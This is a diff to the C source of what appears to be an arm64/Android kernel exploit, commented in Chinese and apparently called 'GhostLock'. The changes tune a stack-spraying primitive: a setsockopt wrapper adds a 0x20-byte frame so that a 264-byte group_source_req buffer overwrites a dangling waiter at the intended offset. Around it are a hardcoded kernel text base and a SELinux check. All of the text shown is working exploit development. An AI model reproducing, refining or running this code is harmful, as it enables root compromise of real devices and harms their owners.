@@ -96,6 +96,7 @@
 #include "target_c1q.h"
 
 int g_soff_base = (int)(STAMP_DEPTH - WAITER_DEPTH);
+static int spring_setsockopt(int fd, int lvl, int opt, void *val, unsigned len);   /* A313 */
 int g_stamp_shift = 0;   /* ★2296：整体平移涂写内容，不改变窗口 */
 
 #define KIMAGE_TEXT_BASE  0xffffff8008080000ULL
@@ -2327,7 +2328,9 @@ static void stamp_waiter(void)
         if (_n < 1) _n = 1;
         r = -1;
         for (long _i = 0; _i < _n; _i++)
-            r = setsockopt(g_sock, IPPROTO_IP, _on, buf, 264 /* group_source_req：必须精确 264，否则内核长度检查直接 EINVAL，不会拷贝 */);
+            r = getenv("G12_SPRING")
+                ? spring_setsockopt(g_sock, IPPROTO_IP, _on, buf, 264)   /* ★A313: 几何 0xa0 */
+                : setsockopt(g_sock, IPPROTO_IP, _on, buf, 264);          /* 几何 0x80 */
       }
       /* ★2189b：原样保留语义，但**不打印**（printf = write = 覆盖刚涂的栈） */
       g_stamp_rr    = r;
@@ -2672,6 +2675,18 @@ static int selinux_enforcing(void)
     return (b[0] == '0') ? 0 : 1;
 }
 
+/* ★A313: springboard —— 多一层 0x20 字节栈帧，把 do_ip_setsockopt 的 gsr 下移 0x20，
+ * 使 waiter - gsr = 0xa0（与参考实现 z3q 的几何一致，family 字段就不再压 rb_right） */
+static __attribute__((noinline)) int spring_setsockopt(int fd, int lvl, int opt, void *val, unsigned len)
+{
+    volatile unsigned long pad[4];
+    int r;
+    pad[0] = (unsigned long)len; pad[1] = (unsigned long)val;
+    pad[2] = (unsigned long)fd;
+    r = setsockopt(fd, lvl, opt, val, len);
+    pad[3] = (unsigned long)r;
+    return r;
+}
 static int run_stage(uint64_t pc, uint64_t right);
 
 /* One full GhostLock stage: create the dangling waiter and trigger the
